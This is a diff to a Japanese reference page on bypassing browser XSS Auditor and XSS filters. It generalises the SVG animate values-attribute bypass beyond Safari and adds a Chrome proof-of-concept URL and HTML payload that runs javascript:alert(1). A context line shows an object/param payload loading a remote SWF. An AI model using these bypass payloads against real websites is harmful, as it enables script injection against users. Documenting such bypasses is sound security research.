@@ -18,7 +18,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [任意のCSSの記述](#任意のcssの記述)
   - [バイパス](#バイパス)
     - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
-    - [SVGアニメーションのvalues属性の利用(Safariのみ)](#svgアニメーションのvalues属性の利用safariのみ)
+    - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
     - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
       - [Flashの利用](#flashの利用)
       - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
@@ -182,12 +182,20 @@ https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%
 <object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
 ```
 
-### SVGアニメーションのvalues属性の利用(Safariのみ)
+### SVGアニメーションのvalues属性の利用
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 
 参考URL:
 * https://bugs.chromium.org/p/chromium/issues/detail?id=709365
+* https://bugs.chromium.org/p/chromium/issues/detail?id=738017
+
+PoC(Chrome):
+
+https://vulnerabledoma.in/bypass/text?q=%3Csvg%3E%3Canimate+xlink%3Ahref%3D%23x+attributeName%3Dhref+values%3D%26%23106%3Bavascript%3Aalert%281%29+%2F%3E%3Ca+id%3Dx%3E%3Crect+width%3D100+height%3D100+%2F%3E%3C%2Fa%3E
+```html
+<svg><animate xlink:href=#x attributeName=href values=&#106;avascript:alert(1) /><a id=x><rect width=100 height=100 /></a>
+```
 
 PoC(Safari):
 
